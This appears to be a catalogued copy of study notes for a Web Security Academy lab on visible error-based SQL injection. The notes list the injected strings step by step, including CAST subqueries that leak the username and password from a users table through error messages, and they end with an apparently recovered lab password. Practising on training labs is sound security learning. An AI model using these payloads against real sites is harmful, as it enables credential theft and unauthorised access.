@@ -1,0 +1,37 @@
+id: wsa/sql-injection/lab-18/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-18/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-18/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 3993033c962a1441ee7081617afb297031b4ef28363408a3153cabfccdca2b2e
+ingest_hash: 6f8366da53e11792a84e163bd499aa4e503b9500544567a098bec81c6c1c49b5
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #18 – Visible error-based SQL injection
+
+  End Goal: Exploit SQL injection to retrieve the admin user's credentials from the users table and log into their account.
+
+  Analysis:
+
+  select trackingId from trackingIdTable where trackingId='pFNjoVuG3fnTFJ3a''
+
+  SELECT * FROM tracking WHERE id = 'pFNjoVuG3fnTFJ3a'--'. Expected  char
+
+  CAST()
+
+  pFNjoVuG3fnTFJ3a' AND CAST((SELECT 1) as int)--
+
+  ' AND 1=CAST((SELECT username from users LIMIT 1) as int)--
+
+  ' AND 1=CAST((SELECT password from users LIMIT 1) as int)--
+
+  fc9v2vqq5gozv1cb0ibj
